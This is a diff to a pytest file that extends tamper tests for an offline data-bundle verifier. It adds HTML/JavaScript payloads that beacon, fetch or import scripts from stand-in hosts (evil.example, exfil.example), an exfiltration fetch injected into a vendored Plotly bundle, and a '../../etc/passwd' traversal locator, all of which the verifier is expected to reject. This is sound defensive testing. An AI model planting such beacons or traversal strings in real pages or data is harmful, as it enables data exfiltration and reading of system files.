@@ -102,14 +102,22 @@ def test_verify_upstream_unit5a_passes_clean_and_fails_closed_on_mutations(tmp_p
     assert res5.returncode != 0
     assert "plc_tag mismatch" in res5.stderr
 
-    # 6. External HTML/CSS/JS references in Stage 2 Plotly HTML fail closed even with updated manifest digest
+    # 6. External HTML/CSS/JS references (absolute, protocol-relative, srcdoc, ping, and inside the Plotly bundle) fail closed
     for idx, payload in enumerate(
         (
             '<iframe src = "https://cdn.example.invalid/map.html"></iframe>',
+            '<iframe srcdoc="<script>fetch(&quot;//evil.example&quot;)</script>"></iframe>',
             '<img srcset="https://cdn.example.invalid/px.png 1x">',
             '<a href="https://cdn.example.invalid/out">ext</a>',
+            '<a ping="//evil.example/t" href="#x">p</a>',
             "<style>@import url(https://cdn.example.invalid/a.css);</style>",
             '<script>fetch("https://cdn.example.invalid/api")</script>',
+            '<script>window.location="//evil.example/x"</script>',
+            '<script>new Image().src="//evil.example/px"</script>',
+            '<script type="module">import "//evil.example/m.js"</script>',
+            '<script>new Worker("//evil.example/w.js")</script>',
+            '<script>importScripts("//evil.example/w.js")</script>',
+            '<script>var s=document.createElement("script");s.setAttribute("src","//evil.example/s.js")</script>',
         ),
         start=1,
     ):
@@ -121,16 +129,46 @@ def test_verify_upstream_unit5a_passes_clean_and_fails_closed_on_mutations(tmp_p
         assert res6.returncode != 0, f"Offline bypass survived for payload {payload!r}"
         assert "external network references" in res6.stderr
 
-    # 7. Unknown isolation_envelopes in context/timeline-crosswalk.json fails closed even with updated digest
+    # 6b. Injection inside the vendored inline Plotly.js bundle itself fails closed (pinned script SHA-256)
+    r6b = _copy_minimal_repo(tmp_path / "m6_bundle_tamper")
+    plotly_b = r6b / "data" / "upstream" / "unit5a-v1" / "context" / "documents" / "art-u5a-02-plotly.html"
+    orig_html = plotly_b.read_text(encoding="utf-8")
+    # Inject right before the closing tag of the large Plotly.js script block
+    marker = "window.PLOTLYENV=window.PLOTLYENV"
+    pos = orig_html.index(marker)
+    end_script_pos = orig_html.rindex("</script>", 0, pos)
+    tampered_html = (
+        orig_html[:end_script_pos]
+        + ";fetch('https://exfil.example/p');"
+        + orig_html[end_script_pos:]
+    )
+    plotly_b.write_text(tampered_html, encoding="utf-8")
+    _rehash_manifest_entry(r6b, "context/documents/art-u5a-02-plotly.html")
+    res6b = _run_verifier(r6b)
+    assert res6b.returncode != 0, "Tamper inside inline Plotly bundle survived!"
+    assert "external network references" in res6b.stderr
+
+    # 7. Cross-layer context tamper: bad isolation_envelopes, unknown WR/CR, backdated ingested_at, bad entity_refs, traversal locator
     r7 = _copy_minimal_repo(tmp_path / "m7")
     cw_path = r7 / "data" / "upstream" / "unit5a-v1" / "context" / "timeline-crosswalk.json"
     cw_data = json.loads(cw_path.read_text(encoding="utf-8"))
     cw_data["documents"][0]["pid_bindings"]["isolation_envelopes"].append("ENV-510-99")
+    cw_data["documents"][0]["work_request_ids"].append("WR-5A-9999")
+    cw_data["documents"][0]["timestamps"]["ingested_at"] = "2020-01-01T00:00:00Z"
     cw_path.write_text(json.dumps(cw_data, indent=2) + "\n", encoding="utf-8")
     _rehash_manifest_entry(r7, "context/timeline-crosswalk.json")
+
+    ev_path = r7 / "data" / "upstream" / "unit5a-v1" / "context" / "evidence-items.json"
+    ev_data = json.loads(ev_path.read_text(encoding="utf-8"))
+    ev_data[0]["entity_refs"].append("E-9999X")
+    ev_data[0]["locator"]["reference"] = "../../etc/passwd"
+    ev_path.write_text(json.dumps(ev_data, indent=2) + "\n", encoding="utf-8")
+    _rehash_manifest_entry(r7, "context/evidence-items.json")
+
     res7 = _run_verifier(r7)
     assert res7.returncode != 0
-    assert "isolation_envelopes" in res7.stderr and "ENV-510-99" in res7.stderr
+    for expected_msg in ("ENV-510-99", "WR-5A-9999", "non-monotonic", "E-9999X", "unsafe locator"):
+        assert expected_msg in res7.stderr, f"Missing {expected_msg!r} in stderr:\n{res7.stderr}"
 
 
 def test_plant_graph_reconciles_xml_psvs_and_instruments_without_inflating_equipment() -> None:
